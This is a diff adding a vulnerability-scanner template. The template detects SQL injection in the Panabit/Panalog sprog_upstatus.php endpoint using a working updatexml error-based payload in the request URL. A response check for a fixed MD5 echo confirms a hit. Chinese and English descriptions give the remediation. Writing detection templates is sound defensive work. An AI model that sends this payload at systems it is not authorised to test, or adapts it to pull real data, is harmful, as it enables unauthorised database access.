@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-panabit-sprogupstatus-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/Maintain/sprog_upstatus.php?status=1&id=1%20and%20updatexml(1,concat(0x7e,(select%20md5(123456)),0x7e),0)&rdb=1'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: id 参数 updatexml 报错注入，回显 select md5(123456) 固定值
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: e10adc3949ba59abbe56e057f20f883e
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: Panabit
+Lang: [php]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Panabit/Panalog 日志审计系统 sprog_upstatus.php SQL 注入（报错回显验证）
+    Description: |
+      Panabit Panalog 日志审计系统 /Maintain/sprog_upstatus.php 的 id 参数未做参数化处理，
+      可通过 updatexml 报错注入带出任意查询结果。
+      判定依据（报错注入固定值回显）：payload 用 concat(0x7e,(select md5(123456)),0x7e)，
+      只有响应包含固定 md5 值 e10adc3949ba59abbe56e057f20f883e 才判定漏洞，误报率极低。
+      已知边界：需 MySQL；报错回显被关闭的环境漏报。
+    Solution: |
+      对 id 参数使用预编译参数化查询；升级 Panabit 官方修复版本。
+  en:
+    Name: Panabit/Panalog sprog_upstatus.php SQL Injection (Error-based Echo Verify)
+    Description: |
+      The id parameter of /Maintain/sprog_upstatus.php in Panabit Panalog is not parameterized,
+      enabling updatexml error-based injection to exfiltrate query results.
+      Detection (fixed-value error echo): the payload uses concat(0x7e,(select md5(123456)),0x7e);
+      a hit requires the fixed md5 e10adc3949ba59abbe56e057f20f883e in the response.
+      Known limits: requires MySQL; error echo disabled environments are not detected.
+    Solution: |
+      Parameterize the id parameter; upgrade to the patched Panabit release.
